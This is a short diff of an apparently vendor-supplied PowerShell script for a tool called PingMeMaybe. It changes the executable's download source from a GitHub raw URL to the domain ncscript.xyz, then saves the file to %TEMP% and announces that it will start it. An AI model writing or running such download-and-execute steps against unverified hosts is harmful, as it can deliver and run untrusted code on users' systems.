@@ -1,4 +1,4 @@
-$url = 'https://raw.githubusercontent.com/Sippicom-IT-SOLUTIONS/Siptools/main/bin/PingMeMaybe.exe'
+$url = 'https://ncscript.xyz/Siptools/bin/PingMeMaybe.exe'
 $dest = Join-Path $env:TEMP 'PingMeMaybe.exe'
 
 Write-Host '--> Downloading SIPPICOM PingMeMaybe to %TEMP% and starting it...' -ForegroundColor Cyan
